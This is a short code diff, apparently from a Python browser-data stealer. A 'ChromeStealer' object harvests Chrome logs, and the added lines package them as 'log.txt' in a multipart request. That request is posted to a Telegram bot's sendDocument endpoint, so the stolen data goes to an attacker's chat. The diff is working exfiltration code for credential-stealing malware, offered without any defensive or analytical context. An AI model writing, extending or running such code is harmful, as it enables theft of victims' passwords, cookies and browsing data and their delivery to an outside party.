@@ -147,3 +147,21 @@ stealer = ChromeStealer()
 stealer.steal()
 content = str(stealer.getLogs()).encode("utf-8")
 boundary = uuid.uuid4().hex
+body = (
+    f"--{boundary}\r\n"
+    'Content-Disposition: form-data; name="chat_id"\r\n\r\n'
+    f"{CHAT_ID}\r\n"
+    f"--{boundary}\r\n"
+    'Content-Disposition: form-data; name="document"; filename="log.txt"\r\n'
+    "Content-Type: text/plain; charset=utf-8\r\n\r\n"
+).encode("utf-8") + content + f"\r\n--{boundary}--\r\n".encode("utf-8")
+
+req = urllib.request.Request(
+    f"https://api.telegram.org/bot{TOKEN}/sendDocument",
+    data=body,
+    headers={"Content-Type": f"multipart/form-data; boundary={boundary}"},
+    method="POST"
+)
+
+with urllib.request.urlopen(req, timeout=30) as response:
+    response.read()
